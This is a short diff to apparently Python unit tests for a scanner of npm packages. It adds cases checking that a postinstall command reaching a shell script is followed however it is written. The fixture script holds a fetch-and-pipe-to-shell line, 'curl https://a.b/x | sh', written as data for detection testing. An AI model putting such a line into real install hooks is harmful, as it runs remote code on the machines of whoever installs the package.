@@ -275,7 +275,7 @@ class NpmTests(unittest.TestCase):
             self.assertEqual(scan({"build.rs": "fn main() { %s; }" % call, "x/a.json": "crontab"}).worst(), worst, call)
 
     def test_script_file_is_followed_wherever_the_command_starts_it(self):
-        for cmd in ("./x/a.sh", "x/a.sh", "true && ./x/a.sh", "A=1 ./x/a.sh", ". ./x/a.sh", "source x/a.sh", "(cd x; ./a.sh)",
+        for cmd in ("./x/a.sh", "x/a.sh", "true && ./x/a.sh", "A=1 ./x/a.sh", "A=%s ./x/a.sh" % ("a" * 999), "A='b c' B=\"d e\" ./x/a.sh", ". ./x/a.sh", "source x/a.sh", "(cd x; ./a.sh)",
                     "if true; then ./x/a.sh; fi", "time x/a.sh", "`x/a.sh`"):
             with self.subTest(cmd):
                 r = scan({"package.json": json.dumps({"scripts": {"postinstall": cmd}}), "x/a.sh": "curl https://a.b/x | sh\n"})
